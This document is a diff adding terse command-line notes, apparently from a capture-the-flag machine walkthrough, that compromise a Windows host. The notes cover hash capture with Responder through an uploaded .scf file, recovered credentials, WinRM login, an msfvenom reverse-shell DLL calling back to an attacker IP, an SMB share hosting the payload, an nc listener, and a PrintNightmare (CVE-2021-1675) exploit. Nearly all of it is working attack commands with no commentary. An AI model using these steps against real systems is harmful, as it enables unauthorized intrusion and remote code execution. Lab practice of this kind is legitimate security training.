@@ -1,0 +1,47 @@
+responder -wrf --lm -v -I tun0
+upload file.scf
+
+user: tony
+pass: liltony
+
+scanner/winrm/winrm_cmd
+	set username tony
+	set password liltony
+	set rhost 10.10.11.106
+	set cmd pwd
+--> C:\Users\tony\Documents
+--> CVE-2021-1675
+
+$ evil-winrm -i 10.10.11.106 -u tony -p liltony
+
+
+----- installation -----
+pip3 uninstall impacket
+git clone https://github.com/cube0x0/impacket
+cd impacket
+python3 ./setup.py install
+----- installation -----
+
+$ msfvenom -p windows/x64/shell_reverse_tcp lhost=10.10.16.64 lport=4554 -f dll -o exploit.dll
+$ leafpad /etc/samba/smb.conf
+[global]
+    map to guest = Bad User
+    server role = standalone server
+    usershare allow guests = yes
+    idmap config * : backend = tdb
+    smb ports = 445
+
+[smb]
+    comment = Samba
+    path = /tmp/
+    guest ok = yes
+    read only = no
+    browsable = yes
+    force user = smbuser
+2$ python3 /usr/share/doc/python3-impacket/examples/smbserver.py kali . 
+3$ nc -lvnp 4554
+$ python3 CVE-2021-1675.py driver/tony:liltony@10.10.11.106 '\\10.10.16.64\kali\exploit.dll'
+
+
+- user: C:\Users\tony\Desktop
+- root: C:\Users\Administrator\Desktop
